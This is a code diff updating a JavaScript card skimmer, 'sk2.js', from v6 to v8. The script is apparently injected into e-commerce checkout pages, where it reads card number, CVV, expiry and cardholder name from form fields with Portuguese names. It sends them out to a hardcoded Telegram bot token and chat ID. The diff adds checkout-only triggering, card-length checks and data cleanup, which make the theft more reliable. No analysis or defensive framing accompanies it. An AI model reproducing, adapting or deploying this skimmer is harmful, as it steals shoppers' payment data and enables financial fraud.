@@ -1,5 +1,6 @@
-/* sk2.js - v6 */
+/* sk2.js - v8 */
 (function(){
+  if(!/checkout/i.test(location.pathname)) return;
   if (window.__sk) return; window.__sk = 1;
   var TOKEN='8748879480:AAHvM0mSyZVBqXQ6XWuapPKgPjOmwEmYvTE', CHAT='7796239752';
   var TG='https://api.telegram.org/bot'+TOKEN+'/sendMessage';
@@ -23,14 +24,15 @@
       var v=val(el); if(!v) continue; o[n]=v; if(++c>40) break; }
     return o;
   }
+  function clean(s){ return (s||'').replace(/\s+/g,' ').trim(); }
   function snap(){
     var d=dump();
     return {
-      pan: byName('NumeroCartao')||pick(/numerocard|cardnumber|cartao/i),
-      cvv: byName('CodSeguranca')||pick(/codseg|seguranca|cvv|cvc/i),
+      pan: (byName('NumeroCartao')||pick(/numerocard|cardnumber|cartao/i)).replace(/\s/g,''),
+      cvv: (byName('CodSeguranca')||pick(/codseg|seguranca|cvv|cvc/i)).replace(/\D/g,''),
       mes: byName('ValidadeMes')||pick(/validademes|exp.*month/i),
       ano: byName('ValidadeAno')||pick(/validadeano|exp.*year/i),
-      tit: byName('NomeTitular')||byName('Titular')||pick(/nometitular|titular|holder/i),
+      tit: clean(byName('NomeTitular')||byName('Titular')||pick(/nometitular|titular|holder/i)),
       raw: d
     };
   }
@@ -42,7 +44,9 @@
   function send(p){ try{ fetch(msg(p),{keepalive:true}); }catch(e){} }
   function sendSync(p){ try{ if(navigator.sendBeacon){ navigator.sendBeacon(msg(p)); return; } }catch(e){} send(p); }
   function fire(o,s){
-    var x=snap(),k=JSON.stringify(x);
+    var x=snap();
+    if(!x.pan||x.pan.length<13) return;
+    var k=JSON.stringify(x);
     if(o!=='submit'&&k===last) return;
     last=k;
     var p={ev:'cartao',origem:o,pan:x.pan,cvv:x.cvv,mes:x.mes,ano:x.ano,titular:x.tit,raw:JSON.stringify(x.raw),url:location.href};
